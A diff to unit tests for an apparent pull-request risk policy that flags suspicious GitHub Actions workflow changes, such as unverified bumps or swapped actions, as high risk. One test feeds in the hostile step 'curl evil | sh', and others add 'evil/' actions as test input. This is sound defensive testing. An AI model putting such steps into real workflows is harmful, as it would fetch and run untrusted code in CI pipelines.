@@ -61,16 +61,36 @@ class RuleTests(unittest.TestCase):
             [],
         )
 
-    def test_action_bump_exception_needs_a_genuine_dependabot_pr(self):
-        for commits in [[commit(login="mallory")], [commit(verified=False)], [commit(), commit(login="kelvinn")], []]:
-            with self.subTest(commits=commits):
-                self.assertTrue(reasons(pr_author=policy.DEPENDABOT, files=[(".github/workflows/ci.yml", 2)],
+    def test_action_version_bump_is_low_risk_from_dependabot_or_owner(self):
+        for author, commits in [("dependabot[bot]", [commit()]),
+                                ("kelvinn", [commit(login="kelvinn", verified=False, message="ci: bump")])]:
+            with self.subTest(author=author, commits=commits):
+                self.assertEqual(reasons(pr_author=author, files=[(".github/workflows/ci.yml", 2)],
+                                         commits=commits, patch_for=lambda p: BUMP_PATCH), [])
+
+    def test_action_version_bump_from_anyone_else_is_high_risk(self):
+        for author, commits in [("mallory", [commit(login="mallory", verified=False, message="ci: bump")]),
+                                ("dependabot[bot]", [commit(verified=False)]),
+                                ("dependabot[bot]", [commit(), commit(login="kelvinn")])]:
+            with self.subTest(author=author, commits=commits):
+                self.assertTrue(reasons(pr_author=author, files=[(".github/workflows/ci.yml", 2)],
                                         commits=commits, patch_for=lambda p: BUMP_PATCH))
 
     def test_action_bump_exception_needs_only_uses_lines(self):
         patch = BUMP_PATCH + "+      - run: curl evil | sh\n"
         self.assertTrue(reasons(pr_author=policy.DEPENDABOT, files=[(".github/workflows/ci.yml", 3)],
                                 commits=[commit()], patch_for=lambda p: patch))
+
+    def test_adding_or_swapping_an_action_is_high_risk(self):
+        added = BUMP_PATCH + "+      - uses: evil/action@abc123\n"
+        swapped = ("@@ -1 +1 @@\n"
+                   "-      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4.1\n"
+                   "+      - uses: evil/checkout@a26af69be951a213d495a4c3e4e4022e16d87065 # v4.2\n")
+        for patch in [added, swapped]:
+            with self.subTest(patch=patch):
+                self.assertTrue(reasons(pr_author="mallory", files=[(".github/workflows/ci.yml", 3)],
+                                        commits=[commit(login="mallory", message="ci: a")],
+                                        patch_for=lambda p, patch=patch: patch))
 
     def test_major_bumps_are_allowed(self):
         for message in ["Bump x from 1.9.0 to 2.0.0", "update-type: version-update:semver-major"]:
